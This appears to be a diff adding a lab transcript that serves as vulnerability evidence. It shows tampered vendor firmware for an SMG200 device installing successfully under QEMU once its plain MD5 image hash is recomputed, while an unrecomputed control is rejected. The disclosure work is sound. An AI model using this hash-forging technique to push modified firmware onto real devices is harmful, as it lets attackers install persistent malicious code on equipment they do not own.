@@ -1,0 +1,35 @@
+# emulation_evidence/glm_run/transcript.txt -- QEMU full-system run, qemu-system-aarch64 10.2.1 (TCG),
+# vendor Linux 4.4.52 + vendor rootfs + vendor init; commands typed on the lab operator console;
+# smg200_firmware_tampered*.bin = vendor 3.20.5.4900 package with fs/install and buildinfo modified
+# (poc/emu/forge.py); the two files differ ONLY in image/image.hash
+===== control: modified package, image.hash NOT recomputed (still the vendor value) =====
+[09:22:29] $ /usr/local/scripts/get_firmware tftp smg200_firmware_tampered_stale_hash.bin 192.168.1.1
+Trying download file 'smg200_firmware_tampered_stale_hash.bin' from server '192.168.1.1' via tftp
+        [... 60 tftp progress-meter lines omitted ...]
+Firmware downloaded. Testing...
+/usr/local/scripts/test_firmware: Start firmware test...
+Bad Hash
+Tested Errors. 3
+[exit code: 3, 70.3s]
+[09:23:40] $ md5sum /tmp/fs/install; ls -d /boot/image 2>&1; ls /tmp/firmware 2>&1
+00ed9b5c4e732eeb3b768c8e33c6b851  /tmp/fs/install
+ls: /boot/image: No such file or directory
+ls: /tmp/firmware: No such file or directory
+[exit code: 1, 0.6s]
+
+===== PoC: same modified package, image.hash recomputed by the attacker (plain MD5) =====
+[09:23:40] $ /usr/local/scripts/get_firmware tftp smg200_firmware_tampered.bin 192.168.1.1
+Trying download file 'smg200_firmware_tampered.bin' from server '192.168.1.1' via tftp
+        [... 61 tftp progress-meter lines omitted ...]
+Firmware downloaded. Testing...
+/usr/local/scripts/test_firmware: Start firmware test...
+Hash correct
+Check firmware version...
+Save Kernel. Please wait...
+Save DevTree. Please wait...
+Save Ramdisk. Please wait...
+Save Filesystem. Please wait...
+Save Filesystem-upd. Please wait...
+Firmware installed
+Please reboot
+[exit code: 0, 84.9s]
